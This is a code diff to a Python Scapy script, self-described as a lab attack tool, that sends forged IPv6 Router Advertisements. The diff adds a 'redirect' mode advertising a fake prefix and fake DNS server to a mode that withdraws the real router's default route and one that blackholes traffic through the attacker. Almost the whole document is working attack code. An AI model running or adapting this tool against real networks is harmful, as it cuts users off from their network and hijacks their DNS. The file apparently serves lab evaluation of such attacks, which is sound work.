@@ -2,14 +2,23 @@
 """
 Rogue IPv6 Router Advertisement -- lab attack tool.
 
-Default mode ("spoof-legit") sends Router Advertisements that carry the
-legitimate router's link-local address while being sent from the attacker's
-own Ethernet address.  The Router Lifetime is 0, so the victim removes the
-legitimate default route and loses connectivity to the server subnet.
+Modes
+-----
+spoof-legit (default)
+    Send RAs that carry the legitimate router's link-local address while
+    being sent from the attacker's own Ethernet address.  Router Lifetime is
+    0, so the victim removes the legitimate default route and loses
+    connectivity to the server subnet.
 
-A second mode ("own") advertises the attacker's own link-local address.
-It is useful for comparing a straightforward rogue router with the
-link-local spoofing variant.
+own
+    Advertise the attacker's own link-local address (a classic rogue router).
+    The victim installs a default route through the attacker, which does not
+    forward traffic.
+
+redirect
+    Advertise the attacker's own link-local address with a long lifetime, a
+    fake on-link prefix and a fake RDNSS (DNS) address.  This models a
+    router/DNS hijack.  It is used as an additional evaluation scenario.
 
 Run this program with sudo (raw sockets are required).
 """
@@ -23,6 +32,8 @@ import time
 try:
     from scapy.all import (
         Ether,
+        ICMPv6NDOptPrefixInfo,
+        ICMPv6NDOptRDNSS,
         ICMPv6NDOptSrcLLAddr,
         ICMPv6ND_RA,
         IPv6,
@@ -34,10 +45,27 @@ except ImportError:
     sys.exit(1)
 
 ATTACKER_IPV4 = "172.25.10.66"
-LEGIT_LL = "fe80::a8bb:ccff:fe00:1"  # EUI-64 of aa:bb:cc:00:00:01
 HOME_DIR = "/home/ubuntu"
+ENV_FILE = os.path.join(HOME_DIR, "lab_env.sh")
 RESULT_DIR = os.path.join(HOME_DIR, ".local", "result")
 LOG_FILE = os.path.join(RESULT_DIR, "attack.log")
+
+
+def load_lab_env():
+    """Evaluate lab_env.sh in bash and return the resulting variables."""
+    try:
+        out = subprocess.check_output(
+            ["/bin/bash", "-c", "set -a; . %s; env -0" % ENV_FILE],
+            stderr=subprocess.DEVNULL,
+        )
+    except (OSError, subprocess.CalledProcessError):
+        return {}
+    env = {}
+    for item in out.split(b"\0"):
+        if b"=" in item:
+            key, value = item.split(b"=", 1)
+            env[key.decode()] = value.decode()
+    return env
 
 
 def find_interface():
@@ -71,14 +99,52 @@ def default_interval():
     return 0.5
 
 
+def normalize_prefix(value):
+    """Return a full IPv6 address string suitable for Scapy's prefix field."""
+    value = value.split("/")[0].rstrip(":")
+    return value + "::"
+
+
+def build_packet(mode, mac, src_ll, fake_prefix, fake_dns):
+    base = (
+        Ether(src=mac, dst="33:33:00:00:00:01")
+        / IPv6(src=src_ll, dst="ff02::1", hlim=255)
+    )
+    ll_option = ICMPv6NDOptSrcLLAddr(lladdr=mac)
+    if mode == "redirect":
+        ra = ICMPv6ND_RA(chlim=64, routerlifetime=1800, prf=1)
+        prefix = ICMPv6NDOptPrefixInfo(
+            prefix=normalize_prefix(fake_prefix),
+            prefixlen=64,
+            L=1,
+            A=1,
+            validlifetime=600,
+            preferredlifetime=300,
+        )
+        dns = ICMPv6NDOptRDNSS(dns=[fake_dns], lifetime=600)
+        return base / ra / ll_option / prefix / dns
+    # spoof-legit withdraws the real router's route with lifetime 0.  own
+    # advertises a long-lived route through the attacker, which does not
+    # forward traffic (a black hole).
+    lifetime = 1800 if mode == "own" else 0
+    ra = ICMPv6ND_RA(chlim=64, routerlifetime=lifetime, prf=1)
+    return base / ra / ll_option
+
+
 def main():
+    env = load_lab_env()
+    legit_ll = env.get("ROUTER_LL", "fe80::a8bb:ccff:fe00:1")
+    fake_prefix = env.get("FAKE_PREFIX", "2001:db8:dead:beef")
+    fake_dns = env.get("FAKE_DNS6", "fe80::1")
+
     parser = argparse.ArgumentParser(description="Send forged IPv6 Router Advertisements")
     parser.add_argument(
         "--mode",
-        choices=["spoof-legit", "own"],
+        choices=["spoof-legit", "own", "redirect"],
         default="spoof-legit",
         help="spoof-legit: use the real router's link-local address (default); "
-        "own: advertise the attacker's own link-local address",
+        "own: advertise the attacker's own link-local address; "
+        "redirect: own address + fake prefix + fake DNS",
     )
     parser.add_argument(
         "--interval",
@@ -94,8 +160,18 @@ def main():
     )
     parser.add_argument(
         "--legit-ll",
-        default=LEGIT_LL,
+        default=legit_ll,
         help="link-local address to impersonate in spoof-legit mode",
+    )
+    parser.add_argument(
+        "--fake-prefix",
+        default=fake_prefix,
+        help="prefix advertised in redirect mode",
+    )
+    parser.add_argument(
+        "--fake-dns",
+        default=fake_dns,
+        help="RDNSS address advertised in redirect mode",
     )
     args = parser.parse_args()
 
@@ -113,16 +189,19 @@ def main():
 
     os.makedirs(RESULT_DIR, exist_ok=True)
 
-    packet = (
-        Ether(src=mac, dst="33:33:00:00:00:01")
-        / IPv6(src=src_ll, dst="ff02::1", hlim=255)
-        / ICMPv6ND_RA(chlim=64, routerlifetime=0, prf=1)
-        / ICMPv6NDOptSrcLLAddr(lladdr=mac)
-    )
-
-    print("[*] interface=%s mac=%s source_ll=%s interval=%.2fs"
-          % (iface, mac, src_ll, interval))
-    print("[*] sending Router Advertisements with Router Lifetime = 0")
+    packet = build_packet(args.mode, mac, src_ll, args.fake_prefix, args.fake_dns)
+    if args.mode == "redirect":
+        print("[*] interface=%s mac=%s source_ll=%s interval=%.2fs"
+              % (iface, mac, src_ll, interval))
+        print("[*] advertising fake prefix=%s and fake DNS=%s"
+              % (args.fake_prefix, args.fake_dns))
+    else:
+        print("[*] interface=%s mac=%s source_ll=%s interval=%.2fs"
+              % (iface, mac, src_ll, interval))
+        if args.mode == "own":
+            print("[*] advertising a long-lived default route through the attacker")
+        else:
+            print("[*] sending Router Advertisements with Router Lifetime = 0")
     print("[*] press Ctrl-C to stop")
 
     sent = 0
@@ -130,12 +209,15 @@ def main():
         while args.count == 0 or sent < args.count:
             sendp(packet, iface=iface, verbose=False)
             sent += 1
-            line = "%s sent RA #%d src=%s mac=%s lifetime=0" % (
+            line = "%s sent RA #%d mode=%s src=%s mac=%s" % (
                 time.strftime("%Y-%m-%dT%H:%M:%S"),
                 sent,
+                args.mode,
                 src_ll,
                 mac,
             )
+            if args.mode == "redirect":
+                line += " fake_prefix=%s fake_dns=%s" % (args.fake_prefix, args.fake_dns)
             print(line, flush=True)
             with open(LOG_FILE, "a") as fh:
                 fh.write(line + "\n")
